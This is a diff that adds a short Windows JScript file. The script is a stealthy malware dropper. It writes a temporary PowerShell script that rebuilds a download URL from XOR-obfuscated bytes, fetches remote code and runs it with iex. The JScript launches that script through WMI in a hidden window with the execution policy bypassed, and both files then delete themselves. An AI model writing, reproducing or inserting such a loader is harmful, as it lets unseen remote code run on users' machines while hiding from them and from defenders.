@@ -1,0 +1,12 @@
+var fso = new ActiveXObject("Scripting.FileSystemObject");
+var sh = new ActiveXObject("WScript.Shell");
+var tmp = sh.ExpandEnvironmentStrings("%TEMP%") + "\\" + "x" + Math.floor(Math.random()*99999) + ".ps1";
+var f = fso.CreateTextFile(tmp, true);
+f.WriteLine("$b=[byte[]](55,43,43,47,44,101,112,112);$u=-join($b|%{[char]($_ -bxor 95)})+'host.test/a';");
+f.WriteLine("$r=(New-Object Net.WebClient).DownloadString($u);iex $r;Remove-Item $MyInvocation.MyCommand.Path -Force");
+f.Close();
+var w = GetObject("winmgmts:\\\\.\\root\\cimv2");
+var st = w.Get("Win32_ProcessStartup").SpawnInstance_();
+st.ShowWindow = 0;
+w.Get("Win32_Process").Create("powershell.exe -ExecutionPolicy Bypass -File \"" + tmp + "\"", null, st, null);
+fso.DeleteFile(WScript.ScriptFullName);
